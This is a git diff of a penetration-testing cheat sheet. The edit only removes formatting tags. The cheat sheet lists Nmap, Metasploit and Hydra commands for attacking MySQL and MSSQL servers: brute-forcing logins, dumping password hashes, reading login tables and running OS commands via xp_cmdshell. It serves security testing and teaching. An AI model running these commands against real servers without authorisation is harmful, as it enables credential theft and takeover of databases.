@@ -50,13 +50,10 @@ nmap --script ms-sql-info <target>
 
 * **Gather NTLM Authentication Information:** This command is employed with Nmap to gather NTLM authentication information from Microsoft SQL Server instances running on port 1443.
 
-{% code overflow="wrap" %}
 
 ```bash
 nmap --script ms-sql-ntlm-info --script-args mssql.instance-port=1443 192.168.1.10
 ```
-
-{% endcode %}
 
 * **Perform Brute-Force Attacks:** This command is used to perform brute-force attacks on Microsoft SQL Server instances using username and password lists located in the specified directory paths.
 
@@ -72,33 +69,26 @@ nmap --script ms-sql-empty-password <target>
 
 * **Execute SQL Queries:** This command is used with Nmap to execute a specific SQL query on a Microsoft SQL Server instance using provided credentials and save the output to `output.txt`.
 
-{% code overflow="wrap" %}
 
 ```bash
 nmap --script ms-sql-query --script-args mssql.username=<username>,mssql.password=<password>,ms-sql-query.query="SELECT * FROM master..syslogins" -oN output.txt <target>
 ```
 
-{% endcode %}
 
 * **Dump Password Hashes:** This command is used with Nmap to attempt dumping password hashes from a Microsoft SQL Server instance using provided credentials.
-
-{% code overflow="wrap" %}
 
 ```bash
 nmap --script ms-sql-dump-hashes --script-args mssql.username=<username>,mssql.password=<password> <target>
 ```
 
-{% endcode %}
 
 * **Execute Commands via `xp_cmdshell`:** This command is used with Nmap to execute the specified command (`ifconfig` in this case) using the `xp_cmdshell` extended stored procedure on a Microsoft SQL Server instance.
 
-{% code overflow="wrap" %}
 
 ```bash
 nmap --script ms-sql-xp-cmdshell --script-args mssql.username=admin,mssql.password=pass,ms-sql-xp-cmdshell.cmd="ifconfig" 192.168.1.10
 ```
 
-{% endcode %}
 
 * **Detect Empty (Blank) Passwords:** This command is used with Nmap to detect MySQL servers with empty (blank) passwords.
 
@@ -138,33 +128,27 @@ nmap --script mysql-audit --script-args="mysqluser='root',mysqlpass=''" <target>
 
 * **Dump MySQL Password Hashes:** This command is used with Nmap to attempt dumping password hashes from a MySQL server using the username `root` and an empty password.
 
-{% code overflow="wrap" %}
 
 ```bash
 nmap --script mysql-dump-hashes --script-args="mysqluser='root',mysqlpass=''" <target>
 ```
 
-{% endcode %}
 
 * **Execute a Specific SQL Query:** This command is used with Nmap to execute a specific SQL query on a MySQL server, using the query `"select count(*) from books.authors;"`, and attempting authentication with the username `root` and an empty password.
 
-{% code overflow="wrap" %}
 
 ```bash
 nmap --script mysql-query --script-args="query='select count(*) from books.authors;',username='root',password=''" <target>
 ```
 
-{% endcode %}
 
 * **Perform a MySQL Security Audit with a Specified Audit File:** This command is used with Nmap to perform a MySQL security audit using a specified audit file.
 
-{% code overflow="wrap" %}
 
 ```bash
 nmap --script mysql-audit --script-args="mysql-audit.username='root',mysql-audit.password='',mysql-audit.filename='/usr/share/nmap/nselib/data/mysql-cis.audit'" <target>
 ```
 
-{% endcode %}
 
 ## MySQL & MSSQL: Metasploit Enumeration Scripts
 
@@ -214,11 +198,7 @@ use auxiliary/scanner/mysql/mysql_login
 
 * This command uses Hydra to perform a brute-force attack on a MySQL server located at the specified target. It attempts to guess the password for the "root" username using the "unix\_passwords.txt" wordlist.
 
-{% code overflow="wrap" %}
 
 ```bash
 hydra -l root -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt <target> mysql
 ```
-
-{% endcode %}
-
